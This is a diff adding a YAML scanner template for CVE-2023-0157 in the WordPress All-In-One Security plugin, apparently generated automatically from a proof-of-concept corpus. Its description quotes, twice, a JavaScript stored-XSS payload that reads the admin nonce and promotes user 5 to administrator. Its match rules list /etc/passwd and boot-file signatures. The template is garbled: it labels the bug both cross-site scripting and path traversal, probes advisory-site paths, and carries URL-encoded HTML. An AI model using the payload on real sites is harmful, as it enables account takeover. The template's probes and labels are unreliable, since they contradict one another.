@@ -1,0 +1,140 @@
+Id:
+VulnIde: 'vuln-Tss-5755'
+Name: 'CVE-2023-0157-WordPress plugin All-In-One Security 跨站脚本漏洞'
+CVEId: 'CVE-2023-0157'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/vulnerability/8248b550-6485-4108-a701-8446ffa35f06'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/threat-intel/vulnerabilities/wordpress-plugins/all-in-one-wp-security-and-firewall/all-in-one-security-aios-514-authenticated-admin-stored-cross-site-scripting'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-0157-WordPress plugin All-In-One Security 跨站脚本漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E** UTE ID**：UTE-2023-0157%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E
+  %3Cul%3E
+  %3Cli%3E漏洞类型 * *：目录遍历%3C/li%3E
+  %3C/ul%3E
+  %3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E** 描述 **：在5.1.4（含）之前的版本中，WordPress的一体化安全（AIOS）插件容易受到目录穿越的攻击。这允许具有管理员级别权限的经过验证的攻击者读取服务器上任意文件的内容。%3C/p%3E
+  %3Cp%3E** 复制步骤 **：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EJust create a test.pdf file with JavaScript content (necessarily in one line) and display the file in the Host system logs.
+  An example of a JavaScript payload increasing the privileges of a user with ID 5
+  <script>
+  fetch("https://<host>/wp-admin/users.php?update=promote")
+   .then(function(response) {
+   return response.text()
+   })
+   .then(function(html) {
+   var parser = new DOMParser();
+   var doc = parser.parseFromString(html, "text/html");
+   return doc.querySelector("#_wpnonce").value;
+   })
+   .then(function(nonce) {
+   fetch("https://<host>/wp-admin/users.php?s=&_wpnonce=" + nonce + "&_wp_http_referer=%2Fwp-admin%2Fusers.php&action=-1&new_role=administrator&changeit=Zmie%C5%84&paged=1&users%5B%5D=5&action2=-1&new_role2=administrator")
+   .then(function(response) {
+   console.log(response.text());
+   })
+   .catch(function(err) { 
+   console.log('Failed to fetch page: ', err); 
+   });
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-10148）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110148
+  https://github.com/b0marek/CVE-2023-0157
+  https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-0157
+  https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-0157%3C/a%3E%3C/li%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-0157-WordPress plugin All-In-One Security 跨站脚本漏洞
+    Description: |
+      【语料描述】CVE-2023-0157-WordPress plugin All-In-One Security 跨站脚本漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E** UTE ID**：UTE-2023-0157%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E
+      %3Cul%3E
+      %3Cli%3E漏洞类型 * *：目录遍历%3C/li%3E
+      %3C/ul%3E
+      %3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E** 描述 **：在5.1.4（含）之前的版本中，WordPress的一体化安全（AIOS）插件容易受到目录穿越的攻击。这允许具有管理员级别权限的经过验证的攻击者读取服务器上任意文件的内容。%3C/p%3E
+      %3Cp%3E** 复制步骤 **：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EJust create a test.pdf file with JavaScript content (necessarily in one line) and display the file in the Host system logs.
+      An example of a JavaScript payload increasing the privileges of a user with ID 5
+      <script>
+      fetch("https://<host>/wp-admin/users.php?update=promote")
+       .then(function(response) {
+       return response.text()
+       })
+       .then(function(html) {
+       var parser = new DOMParser();
+       var doc = parser.parseFromString(html, "text/html");
+       return doc.querySelector("#_wpnonce").value;
+       })
+       .then(function(nonce) {
+       fetch("https://<host>/wp-admin/users.php?s=&_wpnonce=" + nonce + "&_wp_http_referer=%2Fwp-admin%2Fusers.php&action=-1&new_role=administrator&changeit=Zmie%C5%84&paged=1&users%5B%5D=5&action2=-1&new_role2=administrator")
+       .then(function(response) {
+       console.log(response.text());
+       })
+       .catch(function(err) { 
+       console.log('Failed to fetch page: ', err); 
+       });
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-10148）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-10148)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-10148). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
